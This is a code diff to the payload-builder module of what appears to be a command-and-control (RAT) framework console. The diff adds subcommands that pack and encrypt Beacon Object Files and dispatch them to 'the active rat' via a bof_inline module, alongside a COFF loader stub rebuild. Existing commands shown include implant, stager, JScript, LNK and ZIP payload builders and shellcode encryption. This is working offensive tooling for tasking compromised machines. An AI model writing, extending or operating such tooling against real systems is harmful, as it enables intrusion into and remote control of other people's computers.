@@ -26,6 +26,7 @@ try:
     from bab.zip      import embed_in_zip
     from bab.generate import generate_implant, generate_station, list_generators
     from bab.assemble import select_implant_components, select_stager_component, select_profile
+    from bab.bof      import do_bof as _do_bof_pack, rebuild_stub as _rebuild_bof_stub
     HAS_BUILDER = True
 except ImportError as _bab_err:
     HAS_BUILDER  = False
@@ -62,7 +63,7 @@ class BuildMixin:
     # ── build ─────────────────────────────────────────────────────────────────
 
     def do_build(self, arg):
-        """build [show|config|local|implant|stager|jscript|lnk|zip|station|thornldr|encrypt|deliver]  —  Payload builder"""
+        """build [show|config|local|implant|stager|jscript|lnk|zip|station|thornldr|thornbof|encrypt|bof|deliver]  —  Payload builder"""
         parts = arg.strip().split()
         sub   = parts[0].lower() if parts else ""
 
@@ -76,10 +77,12 @@ class BuildMixin:
             "jscript":  self._do_build_jscript,
             "lnk":      self._do_build_lnk,
             "zip":      self._do_build_zip,
-            "station":  self._do_build_station,
+            "station":  lambda: self._do_build_station(parts[1] if len(parts) > 1 else ""),
             "deliver":  self._do_build_deliver,
-            "encrypt":  lambda: self._do_build_encrypt(parts[1:]),
-            "thornldr": self._do_build_thornldr,
+            "encrypt":   lambda: self._do_build_encrypt(parts[1:]),
+            "thornldr":  self._do_build_thornldr,
+            "bof":       lambda: self._do_build_bof(parts[1:]),
+            "thornbof":  self._do_build_thornbof,
         }
         if sub in dispatch:
             dispatch[sub]()
@@ -231,8 +234,37 @@ class BuildMixin:
         if not self._build_guard(require_cargo=True): return
         _rebuild_thornldr_stub()
 
-    def _do_build_station(self):
-        self.do_generate("station")
+    def _do_build_thornbof(self):
+        """Force-recompile the COFF loader stub and update the cache."""
+        if not self._build_guard(require_cargo=True): return
+        _rebuild_bof_stub()
+
+    def _do_build_bof(self, args: list):
+        """Pack a COFF .o BOF file for inline dispatch to the active rat."""
+        if not args:
+            err("Usage: build bof <file.o>")
+            info("Packs and encrypts a Beacon Object File for BOF_INLINE dispatch.")
+            info("Use  run bof_inline  to dispatch the result to the active rat.")
+            return
+        bof_path = args[0]
+        cfg = self._build_cfg()
+        b64 = _do_bof_pack(bof_path, cfg)
+        if not b64:
+            return
+        if not self._need_rat(): return
+        s, url = self._session()
+        if not s: return
+        module_id = self._find_module_by_type(s, url, "bof_inline")
+        if not module_id:
+            err("bof_inline module not found — check modules are loaded")
+            return
+        task_id, _ = self._dispatch_task(s, url, module_id, {"payload": b64}, wait=True)
+        if task_id:
+            ok(f"BOF task complete  {cyan(task_id)}")
+            info(f"Run  {grey(f'output {task_id}')}  to see output")
+
+    def _do_build_station(self, lang: str = ""):
+        self.do_generate(f"station {lang}" if lang else "station")
 
     def _do_build_jscript(self):
         jscript_stager(self._build_cfg())
@@ -281,10 +313,10 @@ class BuildMixin:
         encrypt_shellcode_file(input_path, output_path, self._build_cfg())
 
     def complete_build(self, text, line, begidx, endidx):
-        subs = ["show", "config", "local ", "implant ", "stager ", "jscript", "lnk", "zip", "station", "thornldr", "encrypt", "deliver"]
+        subs = ["show", "config", "local ", "implant ", "stager ", "jscript", "lnk", "zip", "station", "thornldr", "thornbof", "encrypt", "bof ", "deliver"]
         if "local " in line:
             return [o for o in ("on", "off", "status", "toggle") if o.startswith(text)]
-        if "encrypt" in line:
+        if "encrypt" in line or "bof " in line:
             return self._path_complete(text, line, begidx)
         gens = list_generators()
         if "implant " in line:
